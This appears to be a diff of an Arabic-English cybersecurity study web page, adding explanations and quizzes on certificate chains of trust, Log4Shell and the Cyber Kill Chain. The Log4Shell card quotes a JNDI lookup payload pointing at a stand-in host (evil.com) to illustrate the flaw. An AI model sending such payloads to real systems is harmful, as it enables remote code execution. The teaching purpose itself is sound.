 ["Digital certificate","A trusted third party signs a document saying: this public key belongs to this identity.","جهة موثوقة توقّع إن هالمفتاح العام فعلاً حق هالموقع. لأن المفتاح العام لحاله ما يثبت شي.",""],
 ["PKI","The whole system: certificates, the CAs that issue them, and the rules to check them.","النظام كامل: الشهادات، والجهات اللي تصدرها (CA)، وقواعد التحقق.",""],
-["Chain of trust","Root CA → Intermediate CA → Leaf (website) certificate.","الجذر موثوق ومثبّت في جهازك، والوسيط موقّع من الجذر، وشهادة الموقع موقّعة من الوسيط.","Any broken, expired or revoked link → browser warning."],
+["Chain of trust","Root CA → Intermediate CA → Leaf (website) certificate.","الجذر موثوق ومثبّت في جهازك، والوسيط موقّع من الجذر، وشهادة الموقع موقّعة من الوسيط.","Any broken, expired or revoked link → browser warning.","<p><b>🌳 تخيّلها شجرة، والأسماء نفسها تقولها لك:</b></p><ol><li><b>Root = الجذر 🌱:</b> تحت الأرض ومحمي، وهو أصل الثقة. مثبّت من قبل في جهازك ومتصفحك، فأنت تثق فيه بدون ما تسأل.</li><li><b>Intermediate = الغصن 🌿:</b> طالع من الجذر، يعني <b>موقّع من الجذر</b>.</li><li><b>Leaf = الورقة 🍃:</b> طالعة من الغصن، يعني شهادة الموقع <b>موقّعة من الوسيط</b>.</li></ol><p>المتصفح يمشي من الورقة لين يوصل للجذر: الورقة ← الغصن ← الجذر. لو وصل لجذر يعرفه، فالموقع موثوق 🔒.</p><p>🍂 <b>لو انقطع أي غصن</b> (توقيع مكسور، أو شهادة منتهية، أو ملغية) ← الورقة تطيح، والمتصفح يطلع لك تحذير.</p><p>🧠 <b>احفظها:</b> <b>R → I → L</b> = <b>جذر ← غصن ← ورقة</b>. وكل واحد يوقّع على اللي تحته.</p>"],
 ["Certificate lifecycle","Issuance → Expiration (90 days–1 year) → Revocation (CRL or OCSP).","إصدار ← انتهاء (قصيرة عشان يقل الضرر) ← إلغاء مبكر لو انسرق المفتاح الخاص.","Self-signed cert = no CA → warning."]]);
 order("g7so",[["Sender hashes the message","أول شي: المرسل يسوي هاش"],["Sender encrypts the hash with HIS private key","بعدها: يشفّر الهاش بمفتاحه الخاص = التوقيع"],["Message + signature are sent","يرسل الرسالة مع التوقيع"],["Receiver hashes the message himself","المستلم يسوي هاش بنفسه"],["Receiver decrypts the signature with the sender's PUBLIC key","يفك التوقيع بمفتاح المرسل العام"],["The two hashes match → valid","آخر شي: يقارن الهاشين"]],"رتّب خطوات التوقيع الرقمي:",()=>part(7,"so",4));
 order("g7co",[["Root CA","الجذر: مثبّت في نظامك ومتصفحك"],["Intermediate CA","الوسيط: موقّع من الجذر"],["Leaf (website) certificate","آخر شي: شهادة الموقع نفسه"]],"رتّب سلسلة الثقة من الأعلى:",null);
@@ -796,7 +878,7 @@ terms("t8a",[
 ["Internal threats","Malicious insiders (on purpose) and negligent insiders (careless).","من داخل الشركة: قاصد أو مهمل. غالباً تأثيره الأعلى لأن صلاحياته شرعية.",""],
 ["External threats","Individuals, hacktivists, cybercrime groups, nation-state APTs.","من برا: لازم يدخل أول، وهذي الخطوة اللي تركّز عليها أغلب الدفاعات.",""],
 ["4 vulnerability types","Software · Configuration · Authentication & access · Process & people","برمجية · إعدادات · إثبات وصلاحيات · إجراءات وبشر.",""],
-["Log4Shell (CVE-2021-44228)","A Log4j bug: a logged string lets hackers run code. In thousands of products.","ثغرة برمجية + سلسلة توريد، لأن المكتبة داخل آلاف البرامج. CVSS 10.0.",""]]);
+["Log4Shell (CVE-2021-44228)","A Log4j bug: a logged string lets hackers run code. In thousands of products.","ثغرة برمجية + سلسلة توريد، لأن المكتبة داخل آلاف البرامج. CVSS 10.0.","","<p><b>📒 تخيّلها سكرتير يكتب في دفتر:</b></p><ol><li><b>Log4j</b> = مكتبة <b>تسجيل</b> (Log = سجل). السيرفر يستخدمها يكتب كل شي يوصله في دفتر: اسم المستخدم، الرسائل، وغيرها.</li><li>السكرتير المفروض <b>يكتب بس</b>. بس فيه خطأ في الكود: لو الرسالة فيها نص خاص مثل <b>${jndi:ldap://evil.com/a}</b>، ما يكتبه، <b>ينفّذه</b>.</li><li>يعني يروح لسيرفر الهاكر، ويجيب منه كود، ويشغّله ← الهاكر صار يتحكم في السيرفر.</li></ol><p><b>ليش Software flaw؟</b> لأن المشكلة <b>خطأ في الكود</b> نفسه، مو إعداد غلط ولا باسورد.</p><p><b>ليش سلسلة توريد؟</b> لأن الشركات ما كتبت Log4j بنفسها، أخذتها جاهزة وحطتها داخل برامجها. فالثغرة وصلت لآلاف البرامج مرة وحدة.</p><p><b>ليش CVSS 10 (أعلى درجة)؟</b> من الإنترنت، بدون باسورد، سهلة جداً، وتعطي تحكم كامل.</p><p>🧠 <b>احفظها:</b> <b>Log4Shell = اللوق يعطيك شِل</b>. الدفتر اللي المفروض يسجّل، صار ينفّذ.</p><p class=\"tren\" style=\"direction:ltr;text-align:left\"><b>Simple English:</b> Log4j should only <b>write</b> text to a log. With this bug, special text makes it <b>run</b> the hacker's code. It is a software flaw, and it is everywhere because thousands of products use the same library.</p>"]]);
 const VT=["Software flaw","Configuration weakness","Authentication & access","Process & people"];
 quiz("g8v",[
 {q:"Input validation error in a web app.",ar:"خطأ في التحقق من المدخلات.",o:VT,a:0,w:"خطأ في الكود = Software"},
@@ -839,16 +921,16 @@ quiz("g8a",[
 {q:"Spies quietly inside a defense company network for 2 years.",ar:"جواسيس داخل شبكة شركة دفاع لسنتين.",o:TA,a:3,w:"صبر طويل وتجسس = APT"},
 {q:"An employee copies customer data before leaving the company.",ar:"موظف ينسخ بيانات العملاء قبل ما يستقيل.",o:TA,a:4,w:"صلاحية شرعية = Insider"}],()=>part(8,"a",4));
 terms("t8d",[
-["Cyber Kill Chain","Recon → Weaponization & Delivery → Exploitation & Installation → C2 → Actions on objectives","نموذج خطي: استطلاع ← تجهيز وإرسال ← استغلال وتثبيت ← تحكم عن بعد ← تنفيذ الهدف.","Lockheed Martin"],
+["Cyber Kill Chain","Recon → Weaponization & Delivery → Exploitation & Installation → C2 → Actions on objectives","نموذج خطي: استطلاع ← تجهيز وإرسال ← استغلال وتثبيت ← تحكم عن بعد ← تنفيذ الهدف.","Lockheed Martin","<p><b>🏠 تخيّلها حرامي يسرق بيت، بالترتيب:</b></p><ol><li><b>Recon = يراقب البيت 👀:</b> يدوّر مين ساكن، ووين الأبواب، ومتى يطلعون. يعني يجمع معلومات عن الهدف.</li><li><b>Weaponization &amp; Delivery = يجهّز العدة ويوصل للباب 🧰:</b> يجهّز أداة الكسر ويجيبها معه. يعني يجهّز الحمولة الخبيثة ويرسلها (إيميل أو رابط أو فلاش).</li><li><b>Exploitation &amp; Installation = يكسر القفل ويختبي داخل 🔓:</b> يستغل الثغرة ويثبّت برنامجه عشان يقدر يرجع.</li><li><b>C2 = يتصل بالعصابة برا 📞:</b> الجهاز المخترق يكلّم سيرفر الهاكر وياخذ منه أوامر.</li><li><b>Actions on objectives = يسرق 💰:</b> سرقة بيانات، أو تشفير فدية، أو تخريب.</li></ol><p>🧠 <b>احفظها:</b> <b>شوف ← جهّز ← اكسر ← اتصل ← اسرق</b>.</p><p>وبالإنجليزي أول حرف من كل مرحلة <b>R · W · E · C · A</b> = <b>R</b>obbers <b>W</b>ant <b>E</b>asy <b>C</b>ash <b>A</b>lways (الحرامية دايم يبغون فلوس سهلة).</p><p>⚠️ <b>انتبه:</b> المراحل بالأزواج: <b>Weaponization مع Delivery</b>، و<b>Exploitation مع Installation</b>. والأفضل توقفه <b>بدري</b>: كل ما وقفته في مرحلة أبكر كان أحسن.</p><p class=\"tren\" style=\"direction:ltr;text-align:left\"><b>Simple English:</b> A thief first <b>watches</b> the house, then <b>brings his tools</b>, then <b>breaks in and hides</b>, then <b>calls his gang</b> for orders, and finally <b>steals</b>. Robbers Want Easy Cash Always.</p>"],
 ["MITRE ATT&CK","A knowledge base of real attacker behavior: tactic = WHAT, technique = HOW.","قاعدة معرفة لتصرفات المهاجمين. Tactic = وش يبغى، Technique = كيف. مصفوفة مو خطية، المهاجم يقفز بين المراحل.","Shared language for teams"]]);
 order("g8ko",[["Reconnaissance","أول شي: يجمع معلومات عن الهدف"],["Weaponization & Delivery","يجهز الحمولة ويرسلها"],["Exploitation & Installation","يستغل الثغرة ويثبّت البرنامج"],["Command & Control (C2)","الجهاز يتصل بالهاكر"],["Actions on Objectives","آخر شي: سرقة أو تشفير أو تخريب"]],"رتّب Cyber Kill Chain:",()=>part(8,"ko",4));
 quiz("boss8",[
-{q:"Log4Shell: attacker scans for servers running Log4j. Which stage?",ar:"الهاكر يدوّر على سيرفرات فيها Log4j. أي مرحلة؟",o:["Reconnaissance","C2","Actions on objectives"],a:0,w:"البحث عن الهدف = Recon"},
-{q:"He sends a chat message with a malicious string so it gets logged.",ar:"يرسل رسالة فيها نص خبيث عشان ينسجل.",o:["Weaponization & Delivery","Reconnaissance","C2"],a:0,w:"تجهيز وإرسال الحمولة"},
-{q:"Log4j runs his code and he installs a backdoor.",ar:"Log4j يشغّل كوده ويثبّت باب خلفي.",o:["Exploitation & Installation","Delivery","Recon"],a:0,w:"استغلال وتثبيت"},
-{q:"The server connects back to his server for orders.",ar:"السيرفر يتصل بسيرفر الهاكر ياخذ أوامر.",o:["Command & Control","Actions on objectives","Recon"],a:0,w:"C2"},
-{q:"Easiest stage to stop this attack?",ar:"أسهل مرحلة توقف فيها الهجوم؟",o:["Early: patch Log4j / block the malicious string before exploitation","After data is stolen","Never"],a:0,w:"كل ما وقفته أبكر كان أفضل: التحديث يقفل الثغرة قبل الاستغلال"},
-{q:"Why might ATT&CK describe it differently than the Kill Chain?",ar:"ليش ATT&CK يوصفه بشكل مختلف؟",o:["ATT&CK is a matrix of tactics and techniques; attackers can skip around","ATT&CK has only 3 stages","They are the same"],a:0,w:"Kill Chain خطي، و ATT&CK مصفوفة"}],()=>{addXP(30);part(8,"boss",4)});
+{q:"Log4Shell: attacker scans for servers running Log4j. Which stage?",ar:"الهاكر يدوّر على سيرفرات فيها Log4j. أي مرحلة؟",o:["Reconnaissance","C2","Actions on objectives"],a:0,w:"البحث عن الهدف = Recon",hide:1,ex:"scans = يفحص ويدوّر. هو لسا يجمع معلومات عن الأهداف، وما هاجم شي."},
+{q:"He sends a chat message with a malicious string so it gets logged.",ar:"يرسل رسالة فيها نص خبيث عشان ينسجل.",o:["Weaponization & Delivery","Reconnaissance","C2"],a:0,w:"تجهيز وإرسال الحمولة",hide:1,ex:"malicious string = نص خبيث. هو جهّز السلاح (النص) وأرسله للسيرفر، يعني تجهيز وإرسال."},
+{q:"Log4j runs his code and he installs a backdoor.",ar:"Log4j يشغّل كوده ويثبّت باب خلفي.",o:["Exploitation & Installation","Delivery","Recon"],a:0,w:"استغلال وتثبيت",hide:1,ex:"runs his code = الثغرة اشتغلت (استغلال)، و installs a backdoor = ثبّت باب خلفي يرجع منه (تثبيت)."},
+{q:"The server connects back to his server for orders.",ar:"السيرفر يتصل بسيرفر الهاكر ياخذ أوامر.",o:["Command & Control","Actions on objectives","Recon"],a:0,w:"C2",hide:1,ex:"connects back for orders = السيرفر المخترق يتصل بالهاكر ياخذ منه أوامر. هذا التحكم عن بعد، ولسا ما سرق شي."},
+{q:"Easiest stage to stop this attack?",ar:"أسهل مرحلة توقف فيها الهجوم؟",o:["Early: patch Log4j / block the malicious string before exploitation","After data is stolen","Never"],a:0,w:"كل ما وقفته أبكر كان أفضل: التحديث يقفل الثغرة قبل الاستغلال",hide:1,ex:"Easiest stage to stop = أسهل مرحلة توقفه فيها. كل ما وقفته أبكر كان أسهل وأقل ضرر."},
+{q:"Why might ATT&CK describe it differently than the Kill Chain?",ar:"ليش ATT&CK يوصفه بشكل مختلف؟",o:["ATT&CK is a matrix of tactics and techniques; attackers can skip around","ATT&CK has only 3 stages","They are the same"],a:0,w:"Kill Chain خطي، و ATT&CK مصفوفة",hide:1,ex:"describe it differently = يوصفه بشكل مختلف. Kill Chain خط ثابت بالترتيب، و ATT&CK جدول يقدر المهاجم يقفز فيه بين الخانات."}],()=>{addXP(30);part(8,"boss",4)});
 
 /* ===== LAB 4 ===== */
 calc("gl1",[
@@ -1017,16 +1099,17 @@ quiz("fq4t",[
 paint();
 }
 </script>
-<script data-goatcounter="https://fawaz-cyber.goatcounter.com/count" async src="//gc.zgo.at/count.js"></script>
 <!-- STAR 2024 -->
-<style>.star24{display:inline-block;margin-inline-start:8px;font-size:12px;font-family:"Chakra Petch",sans-serif;font-weight:600;color:#ffcf4a;border:1px solid #ffcf4a;border-radius:20px;padding:1px 8px;vertical-align:middle;white-space:nowrap;letter-spacing:0}.term.hot24{border-color:#ffcf4a!important;box-shadow:0 0 0 1px rgba(255,207,74,.35)}.legend24{margin:10px 0 0;padding:8px 14px;border:1px dashed #ffcf4a;border-radius:12px;color:#ffcf4a;font-size:14px}</style>
+<style>.star24{display:inline-block;margin-inline-start:8px;font-size:12px;font-family:"Chakra Petch",sans-serif;font-weight:600;color:#ffcf4a;border:1px solid #ffcf4a;border-radius:20px;padding:1px 8px;vertical-align:middle;white-space:nowrap;letter-spacing:0}.term.hot24{border-color:#ffcf4a!important;box-shadow:0 0 0 1px rgba(255,207,74,.35)}.star24[role=link]{cursor:pointer}.star24[role=link]:hover{background:#ffcf4a;color:var(--bg)}.star24:focus-visible{outline:2px solid #ffcf4a;outline-offset:2px}h3.part.flash24{outline:2px solid #ffcf4a;outline-offset:6px;border-radius:8px}.legend24{margin:10px 0 0;padding:8px 14px;border:1px dashed #ffcf4a;border-radius:12px;color:#ffcf4a;font-size:14px}</style>
 <script>
 (function(){
 const T=["Something you HAVE","Something you ARE","MFA","DAC","MAC","RBAC","ABAC","NGFW","Network Segmentation","Lateral movement","Signature vs Behavior","For confidentiality","For authenticity","Digital signature","3 properties"];
 const H=["Authentication factors","Authorization models","Firewall types","Segmentation","Key pairs","Which key?","Digital signatures"];
-const chip=()=>{const s=document.createElement("span");s.className="star24";s.textContent="⭐ 2024";s.title="جا في فاينل 2024";return s};
-document.querySelectorAll(".term h4").forEach(h=>{const t=h.textContent.trim();if(T.some(x=>t===x||t.startsWith(x+" ")||t.startsWith(x+"\u00a0"))){h.appendChild(chip());h.closest(".term").classList.add("hot24")}});
-document.querySelectorAll("h3.part").forEach(h=>{if(h.closest("#final-2024"))return;if(H.some(x=>h.textContent.includes(x)))h.appendChild(chip())});
+const GO={"Something you HAVE":"f-q1","Something you ARE":"f-q1","Authentication factors":"f-q1","DAC":"f-q1","NGFW":"f-q1","Firewall types":"f-q1","For confidentiality":"f-q1","For authenticity":"f-q1","Digital signature":"f-q1","3 properties":"f-q1","Key pairs":"f-q1","Which key?":"f-q1","Digital signatures":"f-q1","Signature vs Behavior":"f-q2"};
+const go=id=>{const t=document.getElementById(id);if(!t)return;t.scrollIntoView({behavior:"smooth",block:"start"});t.classList.add("flash24");setTimeout(()=>t.classList.remove("flash24"),2000)};
+const chip=k=>{const s=document.createElement("span");s.className="star24";s.textContent="⭐ 2024";const id=GO[k]||"f-q3";s.title="جا في فاينل 2024، اضغط عشان تروح للسؤال";s.setAttribute("role","link");s.tabIndex=0;s.onclick=e=>{e.stopPropagation();go(id)};s.onkeydown=e=>{if(e.key==="Enter"||e.key===" "){e.preventDefault();go(id)}};return s};
+document.querySelectorAll(".term h4").forEach(h=>{const t=h.textContent.trim();const m=T.find(x=>t===x||t.startsWith(x+" ")||t.startsWith(x+"\u00a0"));if(m){h.appendChild(chip(m));h.closest(".term").classList.add("hot24")}});
+document.querySelectorAll("h3.part").forEach(h=>{if(h.closest("#final-2024"))return;const m=H.find(x=>h.textContent.includes(x));if(m)h.appendChild(chip(m))});
 document.querySelectorAll(".menu a").forEach(a=>{if(a.textContent.startsWith("⭐ Final 2026"))a.textContent=a.textContent.replace("⭐","📄");if(H.some(x=>a.textContent.includes(x)))a.append(" ⭐")});
 const first=document.querySelector("section.stage .wrap");
 if(first){const d=document.createElement("div");d.className="legend24 ar";d.innerHTML="⭐ <b>2024</b> = هذا الموضوع جا في فاينل 2024. ركّز عليه!";const sh=first.querySelector(".shead");sh?sh.after(d):first.prepend(d)}
@@ -1060,8 +1143,6 @@ a.addEventListener("click",e=>{e.preventDefault();sec.scrollIntoView({behavior:"
 sec.addEventListener("click",()=>setTimeout(upd,0));sec.addEventListener("keydown",()=>setTimeout(upd,0));upd();
 })();
 </script>
+<script data-goatcounter="https://fawaz-cyber.goatcounter.com/count" async src="//gc.zgo.at/count.js"></script>
 </body>
-
-
-
 </html>
